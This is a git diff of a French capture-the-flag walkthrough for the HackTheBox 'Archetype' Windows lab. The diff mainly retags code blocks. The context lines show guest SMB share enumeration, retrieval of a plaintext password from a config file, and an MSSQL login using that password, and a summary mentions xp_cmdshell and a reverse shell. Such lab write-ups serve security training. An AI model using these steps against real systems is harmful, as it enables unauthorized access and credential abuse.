@@ -2,7 +2,7 @@
 > [!NOTE] Contexte:
 >  Archetype is a very easy Windows machine that features a misconfigured Microsoft SQL server, exposed SMB shares and sensitive data exposure. An exposed SMB share can be accessed without authentication in which sensitive files can be found containing plaintext credentials. These credentials can be used to authenticate to MSSQL as the service account user through Impacket's mssqlclient tool. Command execution can then be achieved by enabling xp_cmdshell after which a reverse shell can be uploaded and triggered to get access to the host. Finally, WinPeas can be used to search for vulnerabilities which reveals a Powershell history file containing the password needed to achieve full privilege escalation.
 
-#### **ip:10.129.95.187**
+#### ** target ip:10.129.95.187**
 ### Sortie Nmap
 
 ```shell
@@ -117,7 +117,7 @@ Nmap done: 1 IP address (1 host up) scanned in 216.51 seconds
 
 ### 445
 
-```php
+```bash
 [May 14, 2026 - 09:20:04 (WAT)] exegol-htb_Dlab Archetype # netexec smb $target -u 'guest' -p '' --shares
 SMB         10.129.95.187   445    ARCHETYPE        [*] Windows Server 2019 Standard 17763 x64 (name:ARCHETYPE) (domain:Archetype) (signing:False) (SMBv1:True) (Null Auth:True)
 SMB         10.129.95.187   445    ARCHETYPE        [+] Archetype\guest: 
@@ -132,13 +132,13 @@ SMB         10.129.95.187   445    ARCHETYPE        IPC$            READ        
 
 On va s’interresser au partage partage backup 
 
-```php
+```bash
 smbclient //$target/backups -U 'guest' -p ''
 ```
 
 On tombe sur un fichier comportant un mot de passe
 
-```php
+```xml
 <DTSConfiguration>
      <DTSConfigurationHeading>
          <DTSConfigurationFileInfo GeneratedBy="..." GeneratedFromPackageName="..." GeneratedFromPackageID="..." GeneratedDate="20.1.2019 10:  01:34"/>
@@ -155,7 +155,7 @@ password:M3g4c0rp123
 
 Ces identifiants vont nous permettre de nous connecter au  serveur microsoft sql avec la commande suivante
 
-```php
+```bash
 mssqlclient.py ARCHETYPE/sql_svc:M3g4c0rp123@$target -windows-auth
 ```
 
